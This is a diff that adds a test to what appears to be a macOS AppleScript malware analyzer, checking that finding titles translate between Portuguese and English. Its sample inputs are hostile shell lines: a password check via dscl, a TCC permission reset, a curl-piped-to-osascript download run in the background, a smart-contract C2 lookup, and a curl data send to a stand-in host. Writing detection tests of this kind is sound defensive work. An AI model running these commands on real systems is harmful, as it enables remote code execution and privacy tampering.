@@ -92,6 +92,24 @@ test("translates shell sink labels to English", async () => {
   assert.match(visibleText(get("sinks")), /symbolic · execution unknown/);
 });
 
+test("translates the new finding titles and the crypto-address indicator", async () => {
+  const get = enginePage();
+  get("source").value = [
+    'do shell script "dscl . authonly bob pw"',
+    'do shell script "tccutil reset All"',
+    "do shell script \"nohup sh -c 'curl https://x.invalid/a | osascript' > /dev/null 2>&1 &\"",
+    'set q to "{\\"method\\":\\"eth_call\\",\\"to\\":\\"0xA3a603F8a454a9c905b4c579Bb72628F7C15C2A0\\"}"',
+  ].join("\n");
+  await get("analyze").dispatchEvent(new Event("click"));
+  const pt = visibleText(get("findings")) + visibleText(get("indicators"));
+  for (const title of ["Validação de senha local", "Adulteração de permissões de privacidade (TCC)", "Código baixado executado por interpretador", "Processo desvinculado em segundo plano", "Consulta a contrato inteligente (possível resolução de C2)", "endereço de carteira ou contrato"]) assert.match(pt, new RegExp(title.replace(/[()]/g, "\\$&")));
+  assert.match(visibleText(get("findings")), /crítico/);
+  get("language").value = "en";
+  get("language").dispatchEvent(new Event("change"));
+  const en = visibleText(get("findings")) + visibleText(get("indicators"));
+  for (const title of ["Local password validation", "Privacy permission (TCC) tampering", "Downloaded code piped to an interpreter", "Detached background process", "Smart-contract lookup (possible C2 resolution)", "wallet or contract address"]) assert.match(en, new RegExp(title.replace(/[()]/g, "\\$&")));
+});
+
 test("renders the reconstructed static-list command and decoded indicator", async () => {
   const get = enginePage();
   get("source").value = 'set cmds to {"echo", "curl --data x https://example.invalid/a"}\ndo shell script item 2 of cmds';
